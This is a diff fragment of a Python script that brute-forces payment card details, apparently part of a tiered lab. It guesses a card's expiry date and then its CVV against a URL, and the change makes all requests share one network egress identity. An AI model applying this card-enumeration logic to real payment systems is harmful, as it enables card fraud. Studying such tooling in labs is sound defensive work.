@@ -147,10 +147,16 @@ def main():
     interval = 1.0 / args.rate if args.rate > 0 else 0.0
     started = time.time()
 
+    # One identity for the whole search. The two phases read meaning into the
+    # sequence of answers, so changing address partway through would only make
+    # the attacker's own signal harder to follow.
+    egress = labcards.build_egress(args)
+
     print(f"tier 5: cracking {pan} at {url}")
+    print(f"  egress: {egress.describe()}")
     print("  phase 1: expiry (<=48 requests)")
 
-    with labcards.new_session(args) as session:
+    with labcards.new_session(args, egress=egress) as session:
         probe = Prober(session, url, pan, args.timeout, tally, interval)
         month, year, cvv = find_expiry(probe)
         if not month:
